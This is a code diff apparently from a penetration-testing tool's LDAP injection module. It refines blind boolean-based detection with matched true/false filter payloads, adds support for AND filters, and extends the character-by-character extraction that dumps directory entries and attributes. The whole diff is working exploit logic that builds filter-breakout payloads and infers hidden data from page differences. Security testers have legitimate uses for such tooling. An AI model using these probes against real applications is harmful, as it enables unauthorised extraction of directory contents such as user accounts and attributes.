@@ -285,25 +285,30 @@ def _detectBoolean(place, parameter):
 
     original = _originalValue(place, parameter) or ""
 
-    for breakout in LDAP_BREAKOUT_PREFIXES:
-        for attr in LDAP_TAUTOLOGY_ATTRIBUTES:
-            # MATCHED controls: true and false share the SAME breakout, the SAME attribute and the
-            # SAME open-fragment shape - only the assertion's truth changes. `(attr=*` matches every
-            # directory entry; `(attr=<sentinel>` matches none. A diverging pair proves the value is
-            # parsed as an LDAP FILTER (the `)(...` escaped the surrounding filter), which a plain
-            # string search cannot reproduce. The old false control was a bare `original+SENTINEL`
-            # (an UNMATCHED ordinary string), so a validation layer or wildcard search could diverge
-            # for reasons unrelated to filter injection - a false positive.
-            truePayload = "%s%s(%s=*" % (original, breakout, attr)
-            falsePayload = "%s%s(%s=%s" % (original, breakout, attr, SENTINEL)
-            template = _boolean(lambda p=truePayload: _send(place, parameter, p),
-                                lambda p=falsePayload: _send(place, parameter, p))
-            # Note: further pair, consisting of the very same characters, so that reaction to the text itself is not taken as an evaluation
-            def twin(base=original + breakout, attr=attr):
-                value = randomStr(10, lowercase=True)
-                return _send(place, parameter, "%s(!(%s=%s))(objectClass=*" % (base, attr, value)), _send(place, parameter, "%s(!(objectClass=*))(%s=%s" % (base, attr, value))
-            if template and evaluated(template, _send(place, parameter, falsePayload) or "", twin, _isError):
-                return template, truePayload, breakout
+    # Note: original value that matches something (i.e. the usual case) keeps both sides of an OR filter true, while a
+    # value that does not match anything keeps both sides of an AND filter false. Hence, both need to be used
+    candidates = [(breakout, attr, original) for breakout in LDAP_BREAKOUT_PREFIXES for attr in LDAP_TAUTOLOGY_ATTRIBUTES]
+    if original:
+        candidates.extend((breakout, "cn", SENTINEL) for breakout in LDAP_BREAKOUT_PREFIXES)
+
+    for breakout, attr, lead in candidates:
+        # MATCHED controls: true and false share the SAME breakout, the SAME attribute and the
+        # SAME open-fragment shape - only the assertion's truth changes. `(attr=*` matches every
+        # directory entry; `(attr=<sentinel>` matches none. A diverging pair proves the value is
+        # parsed as an LDAP FILTER (the `)(...` escaped the surrounding filter), which a plain
+        # string search cannot reproduce. The old false control was a bare `original+SENTINEL`
+        # (an UNMATCHED ordinary string), so a validation layer or wildcard search could diverge
+        # for reasons unrelated to filter injection - a false positive.
+        truePayload = "%s%s(%s=*" % (lead, breakout, attr)
+        falsePayload = "%s%s(%s=%s" % (lead, breakout, attr, SENTINEL)
+        template = _boolean(lambda p=truePayload: _send(place, parameter, p),
+                            lambda p=falsePayload: _send(place, parameter, p))
+        # Note: further pair, consisting of the very same characters, so that reaction to the text itself is not taken as an evaluation
+        def twin(base=lead + breakout, attr=attr):
+            value = randomStr(10, lowercase=True)
+            return _send(place, parameter, "%s(!(%s=%s))(objectClass=*" % (base, attr, value)), _send(place, parameter, "%s(!(objectClass=*))(%s=%s" % (base, attr, value))
+        if template and evaluated(template, _send(place, parameter, falsePayload) or "", twin, _isError):
+            return template, truePayload, breakout
 
     # NOTE: no bare `*`-vs-sentinel fallback. A wildcard returning more records is normal search
     # behavior, not proof of an LDAP filter-boundary escape, and carries no breakout for extraction.
@@ -369,11 +374,16 @@ class _ProbeBuilder(object):
     consume that same application suffix.
     """
 
-    def __init__(self, breakout):
+    def __init__(self, breakout, lead=None):
         self.breakout = breakout or ")"
+        self.lead = SENTINEL if lead is None else lead
 
-    def raw(self, fragment, lead=None):
-        return "%s%s%s" % (lead if lead is not None else SENTINEL, self.breakout, fragment)
+        # Note: dummy assertion must not match in case of an OR filter (lead does not match), while it has to match in case of an AND filter
+        # (Note: 'cn' because values of 'objectClass' are validated by some of the clients, e.g. ldap3)
+        self.eater = "(cn=%s*" % SENTINEL if lead is None else "(objectClass=*"
+
+    def raw(self, fragment):
+        return "%s%s%s" % (self.lead, self.breakout, fragment)
 
     def presence(self, attr, constraint=None, exclusions=None):
         assertion = "(%s=*)" % attr
@@ -394,13 +404,8 @@ class _ProbeBuilder(object):
         return self.raw("(%s=*%s*" % (attr, _ldapLiteral(value)))
 
     def equals(self, attr, value, constraint=None, exclusions=None):
-        assertion = "(%s=%s)" % (attr, _ldapLiteral(value))
-        if constraint or exclusions:
-            return self._compound(assertion, constraint=constraint, exclusions=exclusions)
-
-        # Exact equality cannot be made reliable in an unknown trailing template,
-        # so simple contexts fall back to prefix semantics.
-        return self.prefix(attr, value)
+        # Note: only compound probe has the assertion closed on its own (i.e. does not depend on the trailing template)
+        return self._compound("(%s=%s)" % (attr, _ldapLiteral(value)), constraint=constraint, exclusions=exclusions)
 
     def _compound(self, assertion, constraint=None, exclusions=None):
         clauses = []
@@ -415,15 +420,15 @@ class _ProbeBuilder(object):
         compound = "(&%s%s)" % ("".join(clauses), assertion)
 
         # Dummy suffix eater: the original app template can safely append its tail.
-        return self.raw("%s(objectClass=%s*" % (compound, SENTINEL))
+        return self.raw("%s%s" % (compound, self.eater))
 
 
-def _makeOracle(place, parameter, breakout):
+def _makeOracle(place, parameter, breakout, lead=None):
     """Build the extraction oracle by RECALIBRATING its true/false models on the SAME base + winning
     breakout the extraction payloads use - the `_ProbeBuilder` leads every probe with SENTINEL, so
     the models must too. A matched always-true filter `SENTINEL<breakout>(objectClass=*` (objectClass
-    is on every entry) and a matched always-FALSE `SENTINEL<breakout>(objectClass=<sentinel>` (no
-    entry has it) - same shape, only the assertion's truth changed. The old oracle compared SENTINEL-
+    is on every entry) and a matched always-FALSE `SENTINEL<breakout>(cn=<sentinel>` (no entry has
+    it). The `lead` is the original value in case of an AND filter. The old oracle compared SENTINEL-
     based extraction payloads against an ORIGINAL-based detection template and a bare unreproduced
     SENTINEL false page - a base/shape mismatch. Reproduce both, require separable, else None."""
 
@@ -438,9 +443,9 @@ def _makeOracle(place, parameter, breakout):
             return page
         return cache[payload]
 
-    builder = _ProbeBuilder(breakout)
+    builder = _ProbeBuilder(breakout, lead)
     truePayload = builder.raw("(objectClass=*")
-    falsePayload = builder.raw("(objectClass=%s" % SENTINEL)
+    falsePayload = builder.raw("(cn=%s" % SENTINEL)
     trueModel = request(truePayload)
     falseModel = request(falsePayload)
 
@@ -474,6 +479,7 @@ def _makeOracle(place, parameter, breakout):
     oracle.template = trueModel
     oracle.falsePage = falseModel
     oracle.cache = cache
+    oracle.builder = builder
     return oracle
 
 
@@ -500,7 +506,10 @@ for _ in xrange(LDAP_CHAR_MIN, LDAP_CHAR_MAX + 1):
 
 
 def _exists(oracle, builder, attr, constraint=None, exclusions=None):
-    return oracle.extract(builder.presence(attr, constraint=constraint, exclusions=exclusions))
+    try:
+        return oracle.extract(builder.presence(attr, constraint=constraint, exclusions=exclusions))
+    except InconclusiveError:
+        return False                                    # existence unknown -> skip this attribute
 
 
 def _inferAttribute(oracle, builder, attr, constraint=None, exclusions=None, maxLen=LDAP_MAX_LENGTH, strict=False):
@@ -531,6 +540,12 @@ def _inferAttribute(oracle, builder, attr, constraint=None, exclusions=None, max
             if value.endswith("   "):
                 value = value.rstrip()
                 break
+
+        # Note: end of the value or a character that can't be recovered (e.g. non-ASCII)
+        if value and len(value) < maxLen and not oracle.extract(builder.equals(attr, value, constraint=constraint, exclusions=exclusions)):
+            logger.warning("value of attribute '%s' is truncated because of an unsupported character after '%s'" % (attr, value))
+            if not strict:
+                value += "?"
     except InconclusiveError:
         # a structural caller (entry-key enumeration) must SEE the abort to mark the dump partial - it
         # is NOT end-of-data; a per-value caller instead gets None and renders an inconclusive marker
@@ -548,11 +563,11 @@ def _fingerprintByAttribute(oracle, builder):
         if not _exists(oracle, builder, attr):
             continue
 
-        if expected:
-            if oracle.extract(builder.contains(attr, expected)):
+        try:
+            if not expected or oracle.extract(builder.contains(attr, expected)):
                 return backend
-        else:
-            return backend
+        except InconclusiveError:
+            pass
 
     return None
 
@@ -621,11 +636,8 @@ def _probeRootDSE(oracle, builder):
 
 def _enumerateEntryKeys(oracle, builder):
     for keyAttr in ENTRY_KEY_ATTRIBUTES:
-        try:
-            if not _exists(oracle, builder, keyAttr):
-                continue
-        except InconclusiveError:
-            continue                                    # existence unknown for this key attr -> try next
+        if not _exists(oracle, builder, keyAttr):
+            continue
 
         values, partial = [], False
         while len(values) < LDAP_MAX_RECORDS:
@@ -638,7 +650,12 @@ def _enumerateEntryKeys(oracle, builder):
                 logger.warning("directory entry enumeration became inconclusive after %d entr%s, so the dump is partial" % (len(values), "y" if len(values) == 1 else "ies"))
                 break
 
-            if not value or value in values:            # "" / repeat -> genuine end
+            if not value:                               # genuine end
+                break
+
+            if value in values:                         # truncated value could not be excluded
+                partial = True
+                logger.warning("unable to skip the already identified directory entry %s='%s', so the dump is partial" % (keyAttr, value))
                 break
 
             values.append(value)
@@ -672,11 +689,8 @@ def _dumpEntries(oracle, builder, place, parameter):
                 continue
 
             logger.info("probing attribute '%s'" % attr)
-            try:
-                if not _exists(oracle, builder, attr, constraint=constraint):
-                    continue
-            except InconclusiveError:
-                continue                                # existence unknown -> skip this attribute
+            if not _exists(oracle, builder, attr, constraint=constraint):
+                continue
             # an attribute confirmed to exist but whose value is inconclusive must show the marker, NOT
             # be silently omitted (which would read as "attribute absent")
             value = _inferAttribute(oracle, builder, attr, constraint=constraint)
@@ -784,7 +798,7 @@ def ldapScan():
                 if conf.beep:
                     beep()
 
-                oracle = _makeOracle(place, parameter, breakout)
+                oracle = _makeOracle(place, parameter, breakout) or _makeOracle(place, parameter, breakout, _originalValue(place, parameter) or "")
                 if oracle is None:
                     # detection confirmed, but the extraction true/false models are not reliably
                     # separable -> report the finding WITHOUT dumping (never fabricate directory data)
@@ -811,6 +825,9 @@ def ldapScan():
                 logger.info("%s parameter '%s' reaches an LDAP filter parser (back-end: '%s'), but no exploitable boolean-based blind injection could be established" % (place, parameter, backendHint))
 
     if not slots:
+        if found:
+            logger.info("LDAP scan complete")
+            return
         if tested:
             warnMsg = "no parameter appears to be injectable via LDAP injection (%d tested)" % tested
         else:
@@ -830,8 +847,8 @@ def ldapScan():
         return
 
     # Refine backend fingerprint if we only have a generic hint.
-    builder = _ProbeBuilder(slot.breakout)
     oracle = slot.oracle
+    builder = oracle.builder
     if not slot.backend or slot.backend == "Generic LDAP":
         backend = _fingerprintByAttribute(oracle, builder)
         if backend:
